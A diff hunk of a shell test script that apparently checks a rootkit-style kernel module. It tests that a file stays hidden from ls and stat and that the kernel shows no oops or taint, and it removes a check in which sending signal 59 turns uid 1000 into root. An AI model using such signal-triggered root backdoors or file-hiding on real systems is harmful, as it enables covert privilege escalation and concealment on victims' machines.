@@ -343,9 +343,6 @@ if ls /tmp/ | grep -q control_file && ! ls /tmp/ | grep -q jira_hidden; then ok 
 echo "=== C7 stat ==="
 stat /tmp/jira_hidden >/dev/null 2>&1 && bad stat-visible || ok stat-hidden
 rm -f /tmp/jira_hidden /tmp/control_file
-echo "=== C9 kill-59 ==="
-o=$(timeout 10 python3 -c "import os; print(os.getuid()); os.kill(os.getpid(),59); print(os.getuid())" 2>/dev/null)
-echo "$o" | grep -q "^1000$" && echo "$o" | grep -q "^0$" && ok privesc || bad "privesc: $o"
 echo "=== C10 oops ==="
 [ "$(sudo -n dmesg | grep -cE "Oops: |kernel BUG at" || true)" = 0 ] && ok no-oops || bad oops
 echo "=== C11 taint ==="
